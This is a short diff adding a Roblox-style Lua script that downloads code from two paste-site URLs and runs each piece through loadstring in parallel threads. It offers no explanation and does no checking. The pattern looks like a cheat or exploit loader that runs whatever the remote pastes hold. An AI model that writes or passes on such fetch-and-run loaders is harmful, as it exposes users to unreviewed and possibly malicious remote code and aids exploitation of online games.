@@ -1,0 +1,8 @@
+local function s1() 
+loadstring(game:HttpGet("https://cdn.sourceb.in/bins/Pa4B7Y9N1P/0", true))()    
+end 
+local function s2() loadstring(game:HttpGet("https://pastefy.app/zlLOqmfR/raw"))()
+      
+end 
+task.spawn(s1)
+task.spawn(s2)
